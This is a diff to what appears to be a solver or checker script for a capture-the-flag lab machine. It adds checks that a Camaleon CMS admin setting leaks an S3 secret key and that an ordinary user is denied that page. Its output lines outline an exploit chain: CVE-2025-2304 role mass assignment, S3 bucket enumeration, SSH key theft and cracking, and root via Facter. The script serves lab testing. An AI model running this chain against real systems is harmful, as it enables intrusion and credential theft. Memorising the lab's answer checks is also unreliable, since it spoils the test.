@@ -15,6 +15,7 @@ from bs4 import BeautifulSoup
 from botocore.config import Config
 
 TARGET = os.environ.get("TARGET_URL", "http://facts.htb")
+EXPECTED_CMS_ADMIN = os.environ["EXPECTED_CMS_ADMIN_FLAG"]
 EXPECTED_USER = os.environ["EXPECTED_USER_FLAG"]
 EXPECTED_ROOT = os.environ["EXPECTED_ROOT_FLAG"]
 
@@ -135,8 +136,53 @@ def main() -> None:
 
     access_key = setting("filesystem_s3_access_key")
     secret_key = setting("filesystem_s3_secret_key")
+    require(secret_key == EXPECTED_CMS_ADMIN,
+            "The protected CMS filesystem settings did not return the exact CMS Admin Flag / real S3 Secret Key")
     require(setting("filesystem_s3_bucket_name") == "randomfacts",
             "Camaleon is not configured to use the expected S3 media bucket")
+
+    ordinary = requests.Session()
+    ordinary_username = "ttp" + uuid.uuid4().hex[:10]
+    ordinary_password = "FactsOrdinaryPass123!"
+    _, _, _, ordinary_token = csrf_form(ordinary, "/admin/register")
+    ordinary_registered = ordinary.post(
+        TARGET + "/admin/register",
+        data={
+            "authenticity_token": ordinary_token,
+            "user[first_name]": "Ordinary",
+            "user[last_name]": "Reader",
+            "user[email]": ordinary_username + "@facts.htb",
+            "user[username]": ordinary_username,
+            "user[password]": ordinary_password,
+            "user[password_confirmation]": ordinary_password,
+        },
+        allow_redirects=True,
+        timeout=20,
+    )
+    require(ordinary_registered.status_code == 200 and "/admin/login" in ordinary_registered.url,
+            "A second ordinary account could not register")
+    _, _, _, ordinary_token = csrf_form(ordinary, "/admin/login")
+    ordinary_login = ordinary.post(
+        TARGET + "/admin/login",
+        data={
+            "authenticity_token": ordinary_token,
+            "user[username]": ordinary_username,
+            "user[password]": ordinary_password,
+        },
+        allow_redirects=True,
+        timeout=20,
+    )
+    require(ordinary_login.status_code == 200 and "/admin/dashboard" in ordinary_login.url,
+            "A second ordinary account could not authenticate")
+    denied_settings = ordinary.get(
+        TARGET + "/admin/settings/site?tab=filesystem",
+        allow_redirects=False,
+        timeout=15,
+    )
+    require(denied_settings.status_code in (302, 303, 401, 403),
+            "An ordinary CMS user was not denied access to protected site filesystem settings")
+    require(EXPECTED_CMS_ADMIN not in denied_settings.text,
+            "An ordinary CMS user received the CMS Admin Flag")
 
     s3 = boto3.client(
         "s3",
@@ -246,6 +292,7 @@ def main() -> None:
             "The real Facter custom-facts execution did not return the exact Root Flag")
 
     print("PASS: real Camaleon registration, login and CVE-2025-2304 role mass assignment")
+    print("PASS: protected filesystem settings returned the CMS Admin Flag as the real MinIO S3 Secret Key; ordinary CMS user was denied")
     print("PASS: real CMS S3 settings, MinIO bucket enumeration and encrypted SSH key retrieval")
     print("PASS: ssh2john + John recovered the key passphrase; OpenSSH login reached trivia")
     print("PASS: trivia retrieved the User Flag from /home/william/user.txt")
